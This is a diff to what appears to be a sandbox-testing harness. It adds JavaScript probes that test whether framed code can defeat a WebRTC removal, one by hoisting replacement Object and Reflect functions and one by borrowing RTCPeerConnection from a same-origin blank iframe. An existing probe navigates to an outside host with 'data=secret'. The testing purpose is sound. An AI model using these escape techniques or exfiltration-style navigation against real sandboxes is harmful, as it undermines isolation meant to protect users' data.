@@ -35,6 +35,10 @@ const PROBES = {
   newScript: say + `const s = document.createElement("script"); s.textContent = "parent.postMessage({ probe: 'newScript', v: 'a NEW script RAN' }, '*')"; document.body.append(s); setTimeout(() => say("newScript", "(the new script did not run)"), 1500);`,
   evalCode: say + `try { eval("1+1"); say("evalCode", "eval RAN"); } catch (e) { say("evalCode", "eval refused"); }`,
   navigate: say + `say("navigate", "leaving..."); setTimeout(() => { location.href = "${OUT}/hit?t=${tag}-nav&data=secret"; }, 300);`,
+  // (found by review, 29 Nov 2026) a top-level function declaration replaces a global before ANY code of the script runs, the WebRTC removal included
+  hoistObject: `function Object() {} function Reflect() {}\n` + say + `say("hoistObject", typeof RTCPeerConnection === "function" ? "RTCPeerConnection available" : "gone (" + typeof RTCPeerConnection + ")");`,
+  // a blank frame made by the app shares its origin: can the app reach into it and take that frame's WebRTC?
+  blankFrame: say + `const f = document.createElement("iframe"); document.body.append(f); let v; try { v = typeof f.contentWindow.RTCPeerConnection; } catch (e) { v = "blocked: " + e.name; } say("blankFrame", v === "function" ? "RTCPeerConnection available in a blank frame" : "no (" + v + ")");`,
 };
 const rows = document.getElementById('rows'), seen = {};
 addEventListener('message', e => { if (e.data && e.data.probe) (seen[e.data.probe] ||= []).push(e.data.v); });
